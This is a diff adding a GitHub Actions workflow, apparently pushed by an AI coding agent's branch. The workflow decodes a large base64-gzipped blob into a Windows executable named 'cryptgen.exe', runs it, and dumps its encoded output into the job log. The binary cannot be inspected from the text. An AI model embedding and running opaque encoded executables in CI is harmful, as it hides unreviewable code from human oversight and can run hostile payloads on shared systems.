@@ -1,0 +1,67 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: cryptgen
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > cryptgen.exe
+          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
+          B64
+          set +e
+          timeout 60 ./cryptgen.exe < /dev/null > cryptgen.txt
+          echo "exit=$?"
+          sha256sum cryptgen.txt
+          echo BEGIN-cryptgen
+          gzip -9c cryptgen.txt | base64 -w 4000
+          echo END-cryptgen
